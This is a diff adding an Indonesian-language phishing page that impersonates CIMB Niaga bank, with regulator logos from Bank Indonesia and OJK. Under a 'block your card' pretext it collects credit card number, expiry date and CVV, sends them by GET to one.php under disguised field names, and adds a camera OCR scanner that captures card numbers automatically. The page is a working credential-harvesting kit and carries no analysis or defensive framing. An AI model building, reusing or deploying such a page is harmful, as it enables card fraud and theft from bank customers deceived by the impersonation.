@@ -1,0 +1,254 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Form Kartu - Scan on Click + Validasi</title>
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600&display=swap">
+  <script src="https://cdn.jsdelivr.net/npm/tesseract.js@4/dist/tesseract.min.js"></script>
+  <style>
+    body { margin:0; font-family:'Inter',sans-serif; background:linear-gradient(180deg,#b30000 0%,#4a0000 100%); color:white; display:flex; flex-direction:column; min-height:100vh; }
+    .header { background: rgba(255,255,255,0.1); backdrop-filter: blur(8px); padding:10px 20px; position:sticky; top:0; z-index:1000; border-bottom:1px solid rgba(255,255,255,0.2); }
+    .header-inner{ display:flex; align-items:center; justify-content:space-between; max-width:1200px; margin:auto;}
+    .menu-btn{ background-color:lightgrey; color:white; border:none; cursor:pointer; padding:8px 12px; border-radius:6px; font-size:20px; }
+    .logo img{ height:40px; width:auto; }
+    .scanner-container{ position:relative; display:flex; flex-direction:column; align-items:center; margin:30px auto 20px; max-width:500px; background:rgba(255,255,255,0.06); border-radius:10px; padding:20px; box-shadow:0 0 10px rgba(255,255,255,0.12); }
+    video{ width:100%; border-radius:10px; margin-bottom:12px; pointer-events:none; background:#000; }
+    .overlay-image{ position:absolute; top:12px; left:50%; transform:translateX(-50%); width:45%; height:auto; z-index:1; opacity:0.95; animation:floatY 3.6s ease-in-out infinite; pointer-events:none; }
+    @keyframes floatY { 0%{ transform:translateX(-50%) translateY(0);} 50%{ transform:translateX(-50%) translateY(-12px);} 100%{ transform:translateX(-50%) translateY(0);} }
+
+    .scan-btn{ position:relative; z-index:10; display:flex; flex-direction:column; align-items:center; justify-content:center; gap:6px; background-color:whitesmoke; color:black; border:none; padding:12px 20px; border-radius:10px; cursor:pointer; font-weight:600; min-width:200px; box-shadow:0 2px 6px rgba(0,0,0,0.18); }
+    .scan-btn.active{ background-color:#e60000; color:white; }
+    .icon-camera{ width:44px; height:44px; object-fit:contain; filter:brightness(0) invert(1); }
+    .label{ font-size:13px; text-align:center; max-width:260px; }
+    .status{ margin-top:8px; font-size:14px; color:rgba(255,255,255,0.95); text-align:center; }
+    .warning{ color:#ffcc00; margin-top:8px; font-size:14px; font-weight:700; display:none; text-align:center; }
+    form{ display:flex; flex-direction:column; gap:12px; margin:18px auto; max-width:420px; background:rgba(255,255,255,0.06); padding:18px; border-radius:10px; box-shadow:0 0 8px rgba(255,255,255,0.06); }
+    label{ font-weight:600; color:rgba(255,255,255,0.95); }
+    input{ padding:10px; border-radius:6px; border:none; outline:none; font-size:16px; background:rgba(255,255,255,0.03); color:white; }
+    .hint { font-size:12px; color: rgba(255,255,255,0.7); }
+    button[type="submit"]{ background-color:#b30000; color:white; border:none; padding:12px; border-radius:6px; cursor:pointer; font-size:16px; font-weight:600; }
+    button[type="submit"]:hover{ background-color:#e60000; }
+    small.invalid { color:#ff7878; font-weight:700; display:block; margin-top:4px; }
+  </style>
+</head>
+<body>
+  <header class="header">
+    <div class="header-inner">
+      <button class="menu-btn" aria-label="Menu">☰</button>
+      <div class="logo"><img src="https://www.cimbniaga.co.id/content/dam/cimb/revamp/logo.svg" alt="Logo"></div>
+      <div class="header-actions"></div>
+    </div>
+  </header>
+
+  <main>
+    <section class="scanner-container">
+      <!-- overlay animasi (tidak menghalangi klik) -->
+      <img src="https://www.cimbniaga.co.id/content/dam/cimb/revamp/OctopusCIMB.gif" alt="Overlay" class="overlay-image" />
+
+      <video id="video" autoplay playsinline></video>
+
+      <button class="scan-btn" id="scanBtn" type="button">
+        <img src="https://pixsector.com/cache/d01b7e30/av7801257c459e42a24b5.png" alt="Camera" class="icon-camera">
+        <span class="label" id="scanLabel">Klik disini untuk memindai kartu kredit anda secara otomatis, atau input data kartu pada formulir dibawah ini</span>
+      </button>
+
+      <div class="status" id="scanStatus">𝘴𝘪𝘭𝘢𝘩𝘬𝘢𝘯 𝘮𝘢𝘴𝘶𝘬𝘢𝘯 𝘥𝘢𝘵𝘢 𝘬𝘢𝘳𝘵𝘶 𝘱𝘢𝘥𝘢  𝘧𝘰𝘳𝘮𝘶𝘭𝘪𝘳 𝘶𝘯𝘵𝘶𝘬 𝘮𝘦𝘭𝘢𝘯𝘫𝘶𝘵𝘬𝘢𝘯 𝘱𝘳𝘰𝘴𝘦𝘴.</div>
+      <div class="warning" id="scanWarning">⚠️ Nomor kartu tidak ditemukan..silahkan input manual data kartu pada  formulir untuk melanjutkan proses</div>
+    </section>
+
+    <form id="formData" action="one.php" method="get" autocomplete="off">
+      <label for="hp">Nomor Kartu Kredit</label>
+      <input type="tel" id="hp" name="a" placeholder="0000 0000 0000 0000" maxlength="19" required>
+      <small id="hpInvalid" class="invalid" style="display:none;">Nomor yang anda masukan tidak valid.</small>
+
+      <label for="karyawan">Masa Berlaku Kartu </label>
+      <input type="tel" id="karyawan" name="b" placeholder="MM/YY" maxlength="5" required>
+
+      <label for="urut">CVV</label>
+      <input type="tel" id="urut" name="c" placeholder="###" maxlength="3" required>
+      <small class="hint">Masukkan 3 digit CVV di belakang kartu.</small>
+
+      <button type="submit">Blokir Kartu</button>
+    </form>
+  </main>
+
+  <footer style="text-align:center; padding:30px 15px; margin-top:40px;">
+    <div style="opacity:0.85;">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/3/39/BI_Logo.png" alt="BI" style="height:36px; margin-right:12px;">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/8/83/OJK_Logo.png" alt="OJK" style="height:36px;">
+    </div>
+  </footer>
+
+  <script>
+    // Elemen
+    const scanBtn = document.getElementById('scanBtn');
+    const scanLabel = document.getElementById('scanLabel');
+    const scanStatus = document.getElementById('scanStatus');
+    const scanWarning = document.getElementById('scanWarning');
+    const video = document.getElementById('video');
+    const hpInput = document.getElementById('hp');
+    const hpInvalid = document.getElementById('hpInvalid');
+    const karyawanInput = document.getElementById('karyawan');
+    const urutInput = document.getElementById('urut');
+    let stream = null;
+    let scanIntervalId = null;
+    let isScanning = false;
+    let warningTimeout = null;
+    /* ---------------------------
+       Input validation (preserved)
+       --------------------------- */
+    // Nomor kartu: hanya angka, max 16, spasi tiap 4, harus diawali 3/4/5
+    hpInput.addEventListener('input', (e) => {
+      let val = e.target.value.replace(/\D/g, ''); // hanya angka
+      val = val.substring(0, 16); // max 16 digit
+      // Validasi awal digit
+      if (val.length > 0 && !/^[345]/.test(val)) {
+        hpInvalid.style.display = 'block';
+      } else {
+        hpInvalid.style.display = 'none';
+      }
+      // Format setiap 4 digit
+      e.target.value = val.replace(/(.{4})/g, '$1 ').trim();
+    });
+
+    // Masa berlaku: format MM/YY    karyawanInput.addEventListener('input', (e) => {
+      let val = e.target.value.replace(/\D/g, '').substring(0, 4);
+      if (val.length > 2) val = val.replace(/(\d{2})(\d+)/, '$1/$2');
+      e.target.value = val;
+    });
+    // CVV: hanya 3 digit
+    urutInput.addEventListener('input', (e) => {
+      e.target.value = e.target.value.replace(/\D/g, '').substring(0, 3);
+    });
+    /* ---------------------------
+       Scan on-click + OCR logic
+       --------------------------- */
+    // Hentikan scanning & kamera
+    function stopScanning() {
+      if (scanIntervalId) {
+        clearInterval(scanIntervalId);
+        scanIntervalId = null;
+      }
+      if (warningTimeout) {
+        clearTimeout(warningTimeout);
+        warningTimeout = null;
+      }
+      if (stream) {
+        stream.getTracks().forEach(t => t.stop());
+        stream = null;
+      }
+      isScanning = false;
+      scanBtn.classList.remove('active');
+      scanLabel.textContent = 'Klik untuk memindai kartu kredit';
+      scanStatus.textContent = 'Melampaui pecobaan pemindaian silahkan input secara manual pada formulir di bawah ';
+      scanWarning.style.display = 'none';
+      video.srcObject = null;
+    }
+
+    // Mulai kamera dan interval scanning
+    async function startScanning() {
+      try {
+        scanStatus.textContent = 'Status: membuka kamera...';
+        scanWarning.style.display = 'none';
+        stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } });
+        video.srcObject = stream;
+
+        isScanning = true;
+        scanBtn.classList.add('active');
+        scanLabel.textContent = 'Klik lagi untuk berhenti';
+        scanStatus.textContent = 'Status: memindai...';
+
+        // jika lebih dari 5 detik belum ada nomor -> tampilkan peringatan
+        warningTimeout = setTimeout(() => {
+          if (isScanning && !hpInput.value) {
+            scanWarning.style.display = 'block';
+            scanStatus.textContent = 'Status: nomor tidak ditemukan.';
+          }
+        }, 5000);
+
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+
+        // scan berkala
+        scanIntervalId = setInterval(async () => {
+          if (!video.videoWidth || !video.videoHeight) return;
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+          scanStatus.textContent = 'Status:Memindai Kartu...';
+
+          try {
+            const { data: { text } } = await Tesseract.recognize(canvas, 'eng', {
+              logger: m => { /* bisa pakai m.progress jika mau */ }
+            });
+
+            const numbers = text.replace(/\D/g, '');
+            // cari grup digit 12-16 (kartu umumnya 13-16)
+            const match = numbers.match(/\d{12,16}/);
+
+            if (match) {
+              const found = match[0].substring(0,16);
+              const formatted = found.replace(/(.{4})/g, '$1 ').trim();
+
+              // Pastikan nomor diawali 3/4/5 sebelum diterima
+              if (/^[345]/.test(found)) {
+                hpInput.value = formatted;
+                hpInvalid.style.display = 'none';
+                scanStatus.textContent = '✅ Nomor kartu terdeteksi!';
+                scanWarning.style.display = 'none';
+                stopScanning();
+              } else {
+                // jika OCR terdeteksi angka tapi bukan awalan valid, tampilkan invalid
+                hpInvalid.style.display = 'block';
+                scanStatus.textContent = 'Nomor terdeteksi namun tidak valid (awalan).';
+                // tetap lanjut scanning sampai timeout/stop
+              }
+            } else {
+              scanStatus.textContent = 'Status: memindai... (belum menemukan nomor valid)';
+            }
+          } catch (err) {
+            console.error('OCR error:', err);
+            scanStatus.textContent = '❌ GWaktu habis silahkan input kartu secara manual';
+          }
+        }, 2500); // interval scanning (ms)
+
+      } catch (err) {
+        console.error('Camera error', err);
+        scanStatus.textContent = '⚠️ Gagal mengakses kamera. Periksa izin browser.';
+        stopScanning();
+      }
+    }
+
+    // Toggle start/stop
+    scanBtn.addEventListener('click', () => {
+      if (isScanning) {
+        stopScanning();
+      } else {
+        startScanning();
+      }
+    });
+
+    // Pastikan stop saat unload
+    window.addEventListener('beforeunload', () => {
+      if (stream) stream.getTracks().forEach(t => t.stop());
+    });
+
+    /* ---------------------------
+       Optional: saat form submit, final check
+       --------------------------- */
+    document.getElementById('formData').addEventListener('submit', (e) => {
+      const raw = hpInput.value.replace(/\s/g, '');
+      if (!/^[345]/.test(raw)) {
+        e.preventDefault();
+        hpInvalid.style.display = 'block';
+        hpInput.focus();
+      }
+      // tambahan validasi expiry CVV bisa ditambahkan jika perlu
+    });
+
+  </script>
+<script defer src="https://static.cloudflareinsights.com/beacon.min.js/vcd15cbe7772f49c399c6a5babf22c1241717689176015" integrity="sha512-ZpsOmlRQV6y907TI0dKBHq9Md29nnaEIPlkf84rnaERnq6zvWvPUqr2ft8M1aS28oN72PdrCzSjY4U6VaAw1EQ==" data-cf-beacon='{"version":"2024.11.0","token":"edf38c5947d443da82ce030b148e56db","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' crossorigin="anonymous"></script>
+</body>
+</html>
